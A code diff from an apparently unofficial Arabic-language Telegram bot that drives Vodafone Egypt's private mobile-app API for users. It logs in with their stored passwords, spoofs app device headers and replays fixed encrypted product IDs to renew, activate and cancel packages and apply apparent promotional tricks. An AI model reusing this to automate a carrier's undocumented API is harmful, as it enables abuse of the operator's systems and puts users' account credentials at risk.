@@ -760,7 +1061,7 @@ async def add_two_days(update: Update, user_id: int, context: Optional[ContextTy
             token = user['access_token']
 
         url = "https://mobile.vodafone.com.eg/services/dxl/pom/productOrder"
-        headers = build_base_headers({'api-host': 'ProductOrderingManagement', 'useCase': 'FlexACPRenewal', 'Authorization': f'Bearer {token}', 'api-version': 'v2', 'msisdn': phone, 'X-Request-ID': f'FLEX_{int(now_cairo().timestamp())}'})
+        headers = build_base_headers({'api-host': 'ProductOrderingManagement', 'useCase': 'FlexACPRenewal', 'Authorization': f'Bearer {_clean_bearer(token)}', 'api-version': 'v2', 'msisdn': phone, 'X-Request-ID': f'FLEX_{int(now_cairo().timestamp())}'})
         payload = {"channel": {"name": "MobileApp"}, "orderItem": [{"action": "insert", "id": "FLEX_ROLLOVER", "product": {"characteristic": [{"name": "PaymentMethod", "value": "ACP"}, {"name": "ACP", "value": "True"}, {"name": "SMSID", "value": "MUTE_SMS"}], "encProductId": "8UaJf2TAFkQncd2YduZwRAbXrixRX0FbzsLM/WakGJhTeK0tEE5sc5f4a8TXyo9FYlvdb1bT75cEIo+D1y5rkWQUjSwKtd0EJRxzp9wIrbuKtupFTfAhNLcfTdjt7hDOMkiZSWlblb1Ne9CrZgq2/ptclZCRIlstBSrTme3YLhxCUzhbMrwOuYQoJaMg6uXx/FrIO9Dd3tgz2kTemb36IO5s7N0rSYVzyzPOoHJb5gGC69r3InrZ9JJql/vr5cS+BP33wKGpUNg9P207RLPthMUVyTZSrCnGQMQ+fXXMocCGTEwzOH/D7DRf2GCGg2OHZLL/DfL1cc0Sh6Yoc1hb", "id": "Flex_2021_523", "relatedParty": [{"id": phone, "name": "MSISDN", "role": "Subscriber"}]}, "eCode": 0}], "@type": "FlexACPRenewal"}
         try:
             await query_or_message(update, "⏳ جاري محاولة تزويد الباقة يومين...")
@@ -808,13 +1109,14 @@ async def add_two_days(update: Update, user_id: int, context: Optional[ContextTy
 # ================== محرك باقات الإنترنت (Plus / Extreme) ==================
 INTERNET_OFFERING_URL = "https://mobile.vodafone.com.eg/services/dxl/epo/eligibleProductOffering"
 INTERNET_ORDER_URL = "https://mobile.vodafone.com.eg/services/dxl/pom/productOrder"
+INTERNET_SUBSCRIPTIONS_URL = "https://mobile.vodafone.com.eg/services/dxl/pim/product"
 
 def _internet_api_headers(token: str, phone: str) -> Dict[str, str]:
     return {
         "User-Agent": "okhttp/4.12.0",
         "Connection": "Keep-Alive",
         "Accept": "application/json",
-        "Authorization": f"Bearer {token}",
+        "Authorization": f"Bearer {_clean_bearer(token)}",
         "api-version": "v2",
         "device-id": "7be546fe335911d2",
         "x-agent-operatingsystem": "13",
@@ -826,7 +1128,6 @@ def _internet_api_headers(token: str, phone: str) -> Dict[str, str]:
         "Content-Type": "application/json",
         "Accept-Language": "ar",
     }
-
 
 def _internet_parse_offerings(raw_data: Any, package_type: str) -> List[Dict[str, Any]]:
     """استخراج الباقات من استجابة eligibleProductOffering مع التحقق من حقول التفعيل."""
@@ -904,7 +1205,6 @@ def _internet_parse_offerings(raw_data: Any, package_type: str) -> List[Dict[str
                     elif char_name == "DURATION":
                         duration = str(char.get("value", duration))
 
-            # لا نعرض زر تفعيل لباقة لا تحتوي على المعرفين المطلوبين في طلب الشراء.
             if price > 0 and package_id and enc_product_id:
                 packages.append({
                     "index": len(packages) + 1,
@@ -916,7 +1216,6 @@ def _internet_parse_offerings(raw_data: Any, package_type: str) -> List[Dict[str
                     "duration": duration,
                 })
     return packages
-
 
 def _internet_fetch_packages_sync(token: str, phone: str, package_type: str) -> List[Dict[str, Any]]:
     headers = _internet_api_headers(token, phone)
@@ -934,7 +1233,6 @@ def _internet_fetch_packages_sync(token: str, phone: str, package_type: str) -> 
     if response.status_code != 200:
         raise RuntimeError(f"فشل جلب الباقات من فودافون (HTTP {response.status_code}).")
     return _internet_parse_offerings(response.json(), package_type)
-
 
 def _internet_activate_sync(token: str, phone: str, package: Dict[str, Any]) -> Tuple[bool, str]:
     headers = _internet_api_headers(token, phone)
@@ -967,7 +1265,6 @@ def _internet_activate_sync(token: str, phone: str, package: Dict[str, Any]) -> 
         timeout=30,
     )
     if response.status_code in (200, 201, 202):
-        # 202 قد يعني قبول الطلب للمعالجة وليس اكتمال التفعيل النهائي.
         if response.status_code == 202:
             return True, "تم قبول طلب التفعيل وإرساله للمعالجة. راجع تطبيق أنا فودافون للتأكيد النهائي."
         try:
@@ -985,19 +1282,16 @@ def _internet_activate_sync(token: str, phone: str, package: Dict[str, Any]) -> 
         return False, "الباقة غير مؤهلة للتفعيل على هذا الخط حاليًا."
     return False, f"فشل طلب التفعيل (HTTP {response.status_code}). لم يتم تأكيد تنفيذ العملية."
 
-
 async def _internet_get_packages(phone: str, password: str, package_type: str) -> List[Dict[str, Any]]:
     token, _ = await login_vodafone(phone, password)
     return await asyncio.to_thread(_internet_fetch_packages_sync, token, phone, package_type)
-
 
 async def _internet_activate_package(phone: str, password: str, package: Dict[str, Any]) -> Tuple[bool, str]:
     token, _ = await login_vodafone(phone, password)
     return await asyncio.to_thread(_internet_activate_sync, token, phone, package)
 
-
 def _internet_usage_report_sync(token: str, phone: str) -> str:
-    """قراءة أرصدة الاستهلاك المتبقية من تقرير الاستخدام دون افتراض نوع الباقة."""
+    """قراءة أرصدة الاستهلاك المتبقية من تقرير الاستخدام."""
     url = "https://mobile.vodafone.com.eg/services/dxl/usage/usageConsumptionReport"
     params = {"@type": "aggregated", "bucket.product.publicIdentifier": phone}
     headers = {
@@ -1007,7 +1301,7 @@ def _internet_usage_report_sync(token: str, phone: str) -> str:
         "Accept-Encoding": "gzip",
         "api-host": "usageConsumptionHost",
         "useCase": "aggregated",
-        "Authorization": f"Bearer {token}",
+        "Authorization": f"Bearer {_clean_bearer(token)}",
         "api-version": "v2",
         "device-id": "b26ba335813fad21",
         "x-agent-operatingsystem": "15",
@@ -1074,18 +1368,11 @@ def _internet_usage_report_sync(token: str, phone: str) -> str:
         return "لم تتضمن استجابة فودافون أرصدة متبقية يمكن عرضها لهذا الخط."
     return "\n".join(rows[:18])
 
-
 async def _internet_get_usage_report(phone: str, password: str) -> str:
     token, _ = await login_vodafone(phone, password)
     return await asyncio.to_thread(_internet_usage_report_sync, token, phone)
 
-
-# ================== واجهة باقات الإنترنت ==================
-INTERNET_SUBSCRIPTIONS_URL = "https://mobile.vodafone.com.eg/services/dxl/pim/product"
-
-
 def _internet_get_subscriptions_sync(token: str, phone: str) -> List[Dict[str, Any]]:
-    """قراءة المنتجات والاشتراكات الحالية من واجهة ProductInventoryManagement."""
     headers = _internet_api_headers(token, phone)
     headers.update({
         "api-host": "ProductInventoryManagementHost",
@@ -1111,9 +1398,7 @@ def _internet_get_subscriptions_sync(token: str, phone: str) -> List[Dict[str, A
         return []
     return [item for item in data if isinstance(item, dict)]
 
-
 def _internet_subscription_details(item: Dict[str, Any]) -> Dict[str, Any]:
-    """توحيد بيانات الاشتراك مع عدم اعتبار العنصر قابلاً للإلغاء دون OPT-OUT صريح."""
     if not isinstance(item, dict):
         return {}
 
@@ -1124,7 +1409,6 @@ def _internet_subscription_details(item: Dict[str, Any]) -> Dict[str, Any]:
     if not isinstance(offering, dict):
         offering = {}
 
-    # بعض استجابات Vodafone تعيد المعرفات داخل id[] باستخدام schemeName.
     id_sources = [item.get("id"), offering.get("id")]
     commercial_id = ""
     enc_id = str(offering.get("encProductId") or item.get("encProductId") or "")
@@ -1154,7 +1438,6 @@ def _internet_subscription_details(item: Dict[str, Any]) -> Dict[str, Any]:
     status = str(item.get("status") or offering.get("status") or "")
     name = str(offering.get("name") or item.get("name") or "").strip()
 
-    # OPT-OUT может находиться в характеристики элемента или в specification.
     opt_out = ""
     characteristic_sources = [
         item.get("characteristic"),
@@ -1212,7 +1495,6 @@ def _internet_subscription_details(item: Dict[str, Any]) -> Dict[str, Any]:
         or "إنترنت" in name or "انترنت" in name or "نت" in name
     )
     status_active = status.strip().lower() in {"active", "1", "activated"}
-    # لا نعتمد على السعر أو مجرد وجود المنتج؛ الإلغاء مسموح فقط مع OPT-OUT=Y صريح.
     cancelable = bool(is_internet and status_active and item_id and enc_id and opt_out == "Y")
 
     expiry = ""
@@ -1238,9 +1520,7 @@ def _internet_subscription_details(item: Dict[str, Any]) -> Dict[str, Any]:
         "cancelable": cancelable,
     }
 
-
 def _internet_cancel_subscription_sync(token: str, phone: str, item_id: str, enc_product_id: str) -> Tuple[bool, str]:
-    """إرسال طلب إلغاء MI مطابق لبنية ProductOrderingManagement الملتقطة."""
     if not item_id or not enc_product_id:
         return False, "بيانات الباقة غير مكتملة؛ لم يتم إرسال أي طلب."
 
@@ -1289,13 +1569,11 @@ def _internet_cancel_subscription_sync(token: str, phone: str, item_id: str, enc
         return False, "انتهت جلسة فودافون. سجّل الدخول مرة أخرى."
     return False, f"فودافون لم تؤكد الإلغاء (HTTP {response.status_code}). لم يتم اعتبار العملية ناجحة."
 
-
 async def _internet_get_subscriptions(phone: str, password: str) -> List[Dict[str, Any]]:
     token, _ = await login_vodafone(phone, password)
     raw = await asyncio.to_thread(_internet_get_subscriptions_sync, token, phone)
     parsed = [_internet_subscription_details(item) for item in raw]
     return [item for item in parsed if item["is_internet"]]
-
 
 async def _internet_cancel_subscription(phone: str, password: str, item: Dict[str, Any]) -> Tuple[bool, str]:
     token, _ = await login_vodafone(phone, password)
@@ -1303,7 +1581,6 @@ async def _internet_cancel_subscription(phone: str, password: str, item: Dict[st
         _internet_cancel_subscription_sync, token, phone,
         str(item.get("id") or ""), str(item.get("enc_product_id") or "")
     )
-
 
 async def _show_current_internet_subscriptions(update: Update, user_id: int, context: ContextTypes.DEFAULT_TYPE, cancellation_mode: bool = False) -> None:
     user = await ensure_valid_session(update, user_id)
@@ -1321,10 +1598,10 @@ async def _show_current_internet_subscriptions(update: Update, user_id: int, con
         items = await _internet_get_subscriptions(phone, password)
     except Exception as exc:
         logger.warning("Internet subscriptions lookup failed for user %s: %s", user_id, exc)
-        await query_or_message(update, f"❌ تعذر جلب اشتراكات الإنترنت.\n{exc}")
+        await send_message(update, user_id, f"❌ تعذر جلب اشتراكات الإنترنت.\n{exc}", InlineKeyboardMarkup([[InlineKeyboardButton("🔙 رجوع لباقات النت", callback_data="internet_packages_menu")]]))
         return
     if not items:
-        await query_or_message(update, "ℹ️ لم تُرجع فودافون أي باقات إنترنت مسجلة لهذا الرقم.")
+        await send_message(update, user_id, "ℹ️ لم تُرجع فودافون أي باقات إنترنت مسجلة لهذا الرقم.", InlineKeyboardMarkup([[InlineKeyboardButton("🔙 رجوع لباقات النت", callback_data="internet_packages_menu")]]))
         return
     context.user_data["internet_subscriptions_cache"] = {"phone": phone, "items": items}
     if cancellation_mode:
@@ -1335,8 +1612,10 @@ async def _show_current_internet_subscriptions(update: Update, user_id: int, con
                 "وفق قواعد ملف الخدمات المرجعي.\n\n"
                 "الباقات الأساسية النشطة مستثناة من طلب الحذف؛ لن أرسل طلب إلغاء غير مضمون لها."
             )
-            keyboard = [[InlineKeyboardButton("👁️ معرفة الباقات الموجودة", callback_data="internet_subscriptions_info")],
-                        [InlineKeyboardButton("🔙 رجوع لباقات النت", callback_data="internet_packages_menu")]]
+            keyboard = [
+                [InlineKeyboardButton("👁️ معرفة الباقات الموجودة", callback_data="internet_subscriptions_info")],
+                [InlineKeyboardButton("🔙 رجوع لباقات النت", callback_data="internet_packages_menu")]
+            ]
             markup = InlineKeyboardMarkup(keyboard)
             if update.callback_query:
                 await update.callback_query.edit_message_text(body, reply_markup=markup, parse_mode=None)
@@ -1361,15 +1640,16 @@ async def _show_current_internet_subscriptions(update: Update, user_id: int, con
             expiry = f" — التجديد: {item['expiry']}" if item.get("expiry") else ""
             lines.append(f"{i}. 🌐 {item['name']}\n   الحالة: {item['status']}{price}{expiry}")
         body = "📋 باقات الإنترنت المسجلة على الخط:\n\n" + "\n\n".join(lines)
-        keyboard = [[InlineKeyboardButton("🗑️ إلغاء عنصر مؤهل", callback_data="internet_cancel_info")],
-                    [InlineKeyboardButton("🔄 تحديث القائمة", callback_data="internet_subscriptions_info")],
-                    [InlineKeyboardButton("🔙 رجوع لباقات النت", callback_data="internet_packages_menu")]]
+        keyboard = [
+            [InlineKeyboardButton("🗑️ إلغاء عنصر مؤهل", callback_data="internet_cancel_info")],
+            [InlineKeyboardButton("🔄 تحديث القائمة", callback_data="internet_subscriptions_info")],
+            [InlineKeyboardButton("🔙 رجوع لباقات النت", callback_data="internet_packages_menu")]
+        ]
     markup = InlineKeyboardMarkup(keyboard)
     if update.callback_query:
         await update.callback_query.edit_message_text(body, reply_markup=markup, parse_mode=None)
     else:
         await send_message(update, user_id, body, markup, parse_mode=None)
-
 
 async def _handle_internet_subscription_cancel(update: Update, context: ContextTypes.DEFAULT_TYPE, confirm: bool = False) -> None:
     query = update.callback_query
@@ -1413,7 +1693,6 @@ async def _handle_internet_subscription_cancel(update: Update, context: ContextT
     if not password:
         await query.edit_message_text("🔐 كلمة المرور غير متاحة. سجّل الدخول مرة أخرى.")
         return
-    # تحقق أخير من فودافون قبل الحذف حتى لا نستخدم قائمة قديمة أو معرفًا لم يعد مؤهلاً.
     await query.edit_message_text("🔎 جارٍ التحقق من حالة الباقة قبل الإلغاء...")
     try:
         latest_items = await _internet_get_subscriptions(user["phone"], password)
@@ -1443,7 +1722,6 @@ async def _handle_internet_subscription_cancel(update: Update, context: ContextT
     ])
     await query.edit_message_text(result, reply_markup=keyboard, parse_mode=None)
 
-
 async def show_internet_packages_menu(update: Update, user_id: int, context: Optional[ContextTypes.DEFAULT_TYPE]) -> None:
     is_callback = update.callback_query is not None
     if not await require_subscription_or_free(update, context, is_callback=is_callback, query=update.callback_query if is_callback else None):
@@ -1471,7 +1749,6 @@ async def show_internet_packages_menu(update: Update, user_id: int, context: Opt
     else:
         await send_message(update, user_id, menu_text, markup, parse_mode="Markdown")
 
-
 async def _show_live_internet_packages(update: Update, user_id: int, context: ContextTypes.DEFAULT_TYPE, package_type: str) -> None:
     user = await ensure_valid_session(update, user_id)
     if not user:
@@ -1492,19 +1769,19 @@ async def _show_live_internet_packages(update: Update, user_id: int, context: Co
     try:
         packages = await _internet_get_packages(phone, password, package_type)
     except PermissionError as exc:
-        await query_or_message(update, f"🔒 {exc}")
+        await send_message(update, user_id, f"🔒 {exc}", InlineKeyboardMarkup([[InlineKeyboardButton("🔙 رجوع لباقات النت", callback_data="internet_packages_menu")]]))
         return
     except Exception as exc:
         logger.warning("Internet package lookup failed for user %s (%s): %s", user_id, package_type, exc)
-        await query_or_message(update, f"❌ تعذر جلب {title}.\n{exc}")
+        await send_message(update, user_id, f"❌ تعذر جلب {title}.\n{exc}", InlineKeyboardMarkup([[InlineKeyboardButton("🔙 رجوع لباقات النت", callback_data="internet_packages_menu")]]))
         return
 
     if not packages:
-        await query_or_message(
-            update,
+        await send_message(
+            update, user_id,
             f"ℹ️ لم ترجع فودافون أي باقات {title} مؤهلة لهذا الرقم حاليًا.\n"
             "قد تختلف العروض حسب نظام الخط وأهليته.",
-            parse_mode=None,
+            InlineKeyboardMarkup([[InlineKeyboardButton("🔙 رجوع لباقات النت", callback_data="internet_packages_menu")]])
         )
         return
 
@@ -1514,12 +1791,10 @@ async def _show_live_internet_packages(update: Update, user_id: int, context: Co
         "packages": packages,
     }
     keyboard = []
-    # عرض الباقات في عمودين لتقليل طول القائمة وإظهار عدد أكبر على الشاشة.
     package_buttons = []
     for pkg in packages:
         price = f"{pkg['price']:g}"
         name = str(pkg.get('name') or 'باقة')
-        # اختصار الاسم داخل الزر فقط؛ التفاصيل الكاملة تظهر بعد الاختيار.
         short_name = name.replace('باقة', '').strip()
         label = f"{short_name[:22]} | {price}ج"
         package_buttons.append(InlineKeyboardButton(
@@ -1545,12 +1820,10 @@ async def _show_live_internet_packages(update: Update, user_id: int, context: Co
     else:
         await send_message(update, user_id, "اختر الباقة:", InlineKeyboardMarkup(keyboard))
 
-
 async def _handle_internet_package_selection(update: Update, context: ContextTypes.DEFAULT_TYPE, confirm: bool = False) -> None:
     query = update.callback_query
     user_id = query.from_user.id
     parts = query.data.split("_")
-    # internet_pkg_select_<type>_<index> / internet_pkg_confirm_<type>_<index>
     if len(parts) != 5 or parts[3] not in ("plus", "extreme"):
         await query.edit_message_text("❌ بيانات اختيار الباقة غير صالحة.")
         return
@@ -1615,11 +1888,11 @@ async def _handle_internet_package_selection(update: Update, context: ContextTyp
         context.user_data.pop("internet_pending_package", None)
         return
 
-    # احذف حالة التأكيد قبل بدء الطلب لمنع النقر المكرر.
     context.user_data.pop("internet_pending_package", None)
     await query.edit_message_text("⏳ جارٍ إرسال طلب التفعيل إلى فودافون...", parse_mode=None)
     try:
         success, message = await _internet_activate_package(user["phone"], password, selected)
+        QUICK_DASH_CACHE.pop(user["phone"], None)
         if success:
             log_action(user_id, "INTERNET_PACKAGE_REQUEST_ACCEPTED", f"{package_type}:{selected['name']}:{selected['price']}")
             result_text = (
@@ -1639,7 +1912,6 @@ async def _handle_internet_package_selection(update: Update, context: ContextTyp
         [InlineKeyboardButton("🏠 القائمة الرئيسية", callback_data="main_menu")],
     ])
     await query.edit_message_text(result_text, reply_markup=keyboard, parse_mode=None)
-
 
 async def show_internet_package_info(update: Update, user_id: int, section: str, context: Optional[ContextTypes.DEFAULT_TYPE] = None) -> None:
     if section in ("plus", "extreme"):
@@ -1685,36 +1957,100 @@ async def show_internet_package_info(update: Update, user_id: int, section: str,
     else:
         await send_message(update, user_id, body, keyboard, parse_mode=None)
 
-
-# ================== القائمة الرئيسية وإدارة العائلة (بعد التعديلات) ==================
-async def show_main_menu(update: Update, user_id: int, context: Optional[ContextTypes.DEFAULT_TYPE]) -> None:
+# ================== القائمة الرئيسية وكارت بيانات الخط وإدارة العيلة ==================
+async def show_main_menu(update: Update, user_id: int, context: Optional[ContextTypes.DEFAULT_TYPE], force_refresh: bool = False) -> None:
     if not await require_subscription_or_free(update, context, is_callback=False):
         return
     await clear_previous_messages(update, user_id)
     user = await ensure_valid_session(update, user_id)
     if not user:
-        await show_login_screen(update, user_id, context); return
+        await show_login_screen(update, user_id, context)
+        return
     if context and context.user_data.get('rocket_members') is None:
         context.user_data['rocket_members'] = []
 
-    acc_name = user.get('account_name') or "VF-app"
+    # تحديث تلقائي لاسم حساب أنا فودافون إذا كان محفوظاً باسم افتراضي قديم أو عند طلب التحديث
+    acc_name = (user.get('account_name') or "").strip()
+    if force_refresh or acc_name in GENERIC_ACCOUNT_NAMES:
+        try:
+            fallback_tg = update.effective_user.first_name if update.effective_user and update.effective_user.first_name else "صديقي"
+            fresh_name = await fetch_vodafone_customer_name(user['access_token'], user['phone'], fallback_tg)
+            if fresh_name and fresh_name != acc_name:
+                acc_name = fresh_name
+                save_user(user_id, user['phone'], user['access_token'], user['token_expiry'], acc_name)
+        except Exception:
+            pass
+
+    safe_name = _safe_md(acc_name or "صديقي")
+    snap = await get_quick_account_snapshot(user['access_token'], user['phone'], force=force_refresh)
+    system_label = _safe_md(snap.get("system") or "غير محدد")
+    bal_val = snap.get("balance")
+    balance_label = f"{bal_val:,.2f} جنيه" if isinstance(bal_val, (int, float)) else "غير متاح"
+
     keyboard = [
         [InlineKeyboardButton("🚀 تعليق دعوتين (VIP)", callback_data="sendonly_menu")],
         [InlineKeyboardButton("📅 تزويد يومين", callback_data="add_two_days"), InlineKeyboardButton("🏠 إدارة العائلة", callback_data="show_family")],
-        [InlineKeyboardButton("💰 خصم فليكس", callback_data="flex_discount")],
+        [InlineKeyboardButton("💰 خصم فليكس", callback_data="flex_discount"), InlineKeyboardButton("🪪 بيانات الخط", callback_data="show_line_info")],
         [InlineKeyboardButton("🔄 تحويل انظمه", callback_data="packages_services"), InlineKeyboardButton("📊 نسبة الأونر", callback_data="show_owner_remaining")],
-        [InlineKeyboardButton("🌐 باقات نت", callback_data="internet_packages_menu")],
+        [InlineKeyboardButton("🌐 باقات نت", callback_data="internet_packages_menu"), InlineKeyboardButton("🔄 تحديث اللوحة", callback_data="refresh_main_menu")],
         [InlineKeyboardButton("🔄 حساب آخر", callback_data="another_account"), InlineKeyboardButton("📞 أرقامي المحفوظة", callback_data="show_saved")]
     ]
     text = (
-        f"👑 **أهلاً بيك يـ  {acc_name} في لوحة التحكم** 👑\n"
+        f"👑 **أهلاً بيك يـ {safe_name} في لوحة التحكم** 👑\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
-        f"👤 **اسم الحساب:** `{acc_name}`\n"
+        f"👤 **اسم الحساب:** `{safe_name}`\n"
         f"📱 **الرقم الحالي:** `{user['phone']}`\n"
+        f"🧬 **النظام:** `{system_label}`\n"
+        f"💳 **الرصيد المتاح:** `{balance_label}`\n"
         "🛡️ **نظام الحماية:** مــفــعـل ✅\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "اختر الخدمة المطلوبة من الأزرار أدناه 👇🏻:"
     )
+    await send_message(update, user_id, text, InlineKeyboardMarkup(keyboard), parse_mode='Markdown')
+
+async def show_line_info_screen(update: Update, user_id: int, context: Optional[ContextTypes.DEFAULT_TYPE]) -> None:
+    """كارت بيانات حساب أنا فودافون التفصيلي (من النسخة الجبارة)."""
+    is_cb = update.callback_query is not None
+    if not await require_subscription_or_free(update, context, is_callback=is_cb, query=update.callback_query if is_cb else None):
+        return
+    user = await ensure_valid_session(update, user_id)
+    if not user:
+        await show_login_screen(update, user_id, context)
+        return
+
+    await query_or_message(update, "⏳ جاري جلب بيانات حساب أنا فودافون...")
+    info, snap, owner_rem = await asyncio.gather(
+        get_line_info(user['access_token'], user['phone']),
+        get_quick_account_snapshot(user['access_token'], user['phone'], force=True),
+        get_owner_remaining(user['access_token'], user['phone']),
+        return_exceptions=True
+    )
+    info = info if isinstance(info, dict) else {}
+    snap = snap if isinstance(snap, dict) else {}
+    owner_rem = owner_rem if isinstance(owner_rem, str) else None
+
+    full_name = _safe_md(info.get("full_name") or user.get("account_name") or "غير محدد")
+    if full_name and full_name not in GENERIC_ACCOUNT_NAMES and full_name != user.get("account_name"):
+        save_user(user_id, user['phone'], user['access_token'], user['token_expiry'], full_name)
+
+    bal_val = snap.get("balance")
+    balance_label = f"{bal_val:,.2f} جنيه" if isinstance(bal_val, (int, float)) else "غير متاح"
+    text = (
+        "🪪 **بطاقة بيانات حساب أنا فودافون**\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"👤 **الاسم الكامل:** `{full_name}`\n"
+        f"📱 **رقم الخط:** `{user['phone']}`\n"
+        f"🧬 **النظام:** `{_safe_md(snap.get('system') or 'غير محدد')}`\n"
+        f"💰 **الرصيد:** `{balance_label}`\n"
+        f"📊 **نسبة الأونر المتبقية:** `{_safe_md(owner_rem or 'غير متاح')}`\n"
+        f"🆔 **رقم العميل:** `{_safe_md(snap.get('customer_id') or '—')}`\n"
+        f"📄 **رقم العقد:** `{_safe_md(snap.get('contract_id') or '—')}`\n"
+        "━━━━━━━━━━━━━━━━━━━━"
+    )
+    keyboard = [
+        [InlineKeyboardButton("🔄 تحديث البيانات", callback_data="show_line_info")],
+        [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]
+    ]
     await send_message(update, user_id, text, InlineKeyboardMarkup(keyboard), parse_mode='Markdown')
 
 async def show_family_screen(update: Update, user_id: int, context: Optional[ContextTypes.DEFAULT_TYPE]) -> None:
@@ -1728,7 +2064,7 @@ async def show_family_screen(update: Update, user_id: int, context: Optional[Con
     try:
         members = await get_family_members(user['access_token'], user['phone'])
     except Exception as e:
-        await send_message(update, user_id, f"خطأ: {str(e)}"); return
+        await send_message(update, user_id, f"❌ خطأ: {str(e)}", InlineKeyboardMarkup([[InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]])); return
     active, pending = members.get('active', []), members.get('pending', [])
     filtered_pending = [p for p in pending if p['phone'] not in [a['phone'] for a in active]]
     rocket_list = context.user_data.get('rocket_members', []) if context else []
@@ -1744,10 +2080,16 @@ async def show_family_screen(update: Update, user_id: int, context: Optional[Con
             [InlineKeyboardButton("🗑️ حذف الفرد", callback_data=f"del_{p['phone']}")]
         ]
         await send_message(update, user_id, f"📞 الفرد: {p['phone']}{' 🚀' if p['count'] >= 2 else ''}\n⏳ بانتظار القبول\n📊 النسبة: {p['flex']} فلكس", InlineKeyboardMarkup(keyboard))
+
+    bottom_controls = [
+        [InlineKeyboardButton("📊 استهلاك الأعضاء", callback_data="show_consumption"), InlineKeyboardButton("🔄 تحديث", callback_data="refresh_family")],
+        [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]
+    ]
     if len(active) < 2:
-        await send_message(update, user_id, "📝 دعوة فرد جديد: اختر نسبة من الأزرار أدناه 📞", InlineKeyboardMarkup([[InlineKeyboardButton("فلكس 5200", callback_data="invite_40"), InlineKeyboardButton("فلكس 2600", callback_data="invite_20"), InlineKeyboardButton("فلكس 1300", callback_data="invite_10")], [InlineKeyboardButton("🔄 تحديث", callback_data="refresh_family")], [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]]))
+        invite_kb = [[InlineKeyboardButton("فلكس 5200", callback_data="invite_40"), InlineKeyboardButton("فلكس 2600", callback_data="invite_20"), InlineKeyboardButton("فلكس 1300", callback_data="invite_10")]] + bottom_controls
+        await send_message(update, user_id, "📝 دعوة فرد جديد: اختر نسبة من الأزرار أدناه 📞", InlineKeyboardMarkup(invite_kb))
     else:
-        await send_message(update, user_id, "العائلة ممتلئة (2 أعضاء). لا يمكن إضافة المزيد.", InlineKeyboardMarkup([[InlineKeyboardButton("🔄 تحديث", callback_data="refresh_family")], [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]]))
+        await send_message(update, user_id, "العائلة ممتلئة (2 أعضاء). لا يمكن إضافة المزيد.", InlineKeyboardMarkup(bottom_controls))
 
 async def show_owner_remaining(update: Update, user_id: int, context: Optional[ContextTypes.DEFAULT_TYPE]) -> None:
     is_cb = update.callback_query is not None
@@ -1774,15 +2116,19 @@ async def show_consumption(update: Update, user_id: int, context: Optional[Conte
     try:
         active_members = (await get_family_members(user['access_token'], user['phone'])).get('active', [])
         if not active_members:
-            await send_message(update, user_id, "ℹ️ لا يوجد أعضاء نشطون في العائلة لعرض استهلاكهم."); return
+            await send_message(update, user_id, "ℹ️ لا يوجد أعضاء نشطون في العائلة لعرض استهلاكهم.", InlineKeyboardMarkup([[InlineKeyboardButton("🏠 العودة للعائلة", callback_data="show_family")], [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]])); return
     except Exception as e:
-        await send_message(update, user_id, f"خطأ: {str(e)}"); return
+        await send_message(update, user_id, f"❌ خطأ: {str(e)}", InlineKeyboardMarkup([[InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]])); return
     await send_message(update, user_id, "📊 جاري جلب استهلاك الأعضاء...")
     results = []
     for member in active_members:
         consumption = await get_member_consumption_from_owner(user['access_token'], user['phone'], member['phone'])
         results.append(f"📞 {member['phone']}\n✅ المتبقي: {consumption['remaining']}\n📉 المستخدم: {consumption['used']}" if consumption else f"📞 {member['phone']}\n❌ لم نتمكن من جلب استهلاكه (قد لا يكون مفعلاً أو هناك خطأ).")
-    await send_message(update, user_id, "📊 استهلاك الفليكسات للأعضاء:\n\n" + "\n\n".join(results) if results else "❌ حدث خطأ أثناء جلب الاستهلاك.", InlineKeyboardMarkup([[InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]]))
+    kb = InlineKeyboardMarkup([
+        [InlineKeyboardButton("🏠 العودة لإدارة العائلة", callback_data="show_family")],
+        [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]
+    ])
+    await send_message(update, user_id, "📊 استهلاك الفليكسات للأعضاء:\n\n" + "\n\n".join(results) if results else "❌ حدث خطأ أثناء جلب الاستهلاك.", kb)
 
 async def show_saved_numbers(update: Update, user_id: int, context: Optional[ContextTypes.DEFAULT_TYPE]) -> None:
     is_cb = update.callback_query is not None
@@ -1791,20 +2137,24 @@ async def show_saved_numbers(update: Update, user_id: int, context: Optional[Con
     numbers = get_saved_numbers(user_id)
     if not numbers:
         await send_message(update, user_id, "📭 لا توجد أرقام محفوظة. يمكنك إضافة رقم باستخدام /savenumber <رقم>", InlineKeyboardMarkup([[InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]])); return
+    current_user = get_user(user_id)
+    current_phone = current_user['phone'] if current_user else ""
     keyboard = []
     for num in numbers:
         acc_name = get_saved_account_name(user_id, num)
-        label = f"{num} ({acc_name})" if acc_name else num
-        if get_valid_token(user_id, num):
+        label = f"{num} ({acc_name})" if acc_name and acc_name not in GENERIC_ACCOUNT_NAMES else num
+        if num == current_phone:
+            label += " ✅"
+        elif get_valid_token(user_id, num):
             label += " 🔑"
         keyboard.append([InlineKeyboardButton(label, callback_data=f"use_num_{num}"), InlineKeyboardButton("🗑 حذف", callback_data=f"del_num_{num}")])
     keyboard.append([InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")])
-    await send_message(update, user_id, "📞 أرقامي المحفوظة (🔑=توكن صالح):\nاختر رقم لتسجيل الدخول به أو حذفه:", InlineKeyboardMarkup(keyboard))
+    await send_message(update, user_id, "📞 أرقامي المحفوظة (✅=النشط حالياً | 🔑=توكن صالح):\nاختر رقم لتسجيل الدخول به أو حذفه:", InlineKeyboardMarkup(keyboard))
 
-    # ================== خصم فليكس (تفعيل لحظي + حجز 12:01 منتصف الليل) ==================
+# ================== خصم فليكس (تفعيل لحظي + حجز 12:01 منتصف الليل) ==================
 class FlexDiscountService:
     def __init__(self, token: str, phone: str):
-        self.token = token
+        self.token = _clean_bearer(token)
         self.phone = phone
         self.session = HTTP_SESSION
 
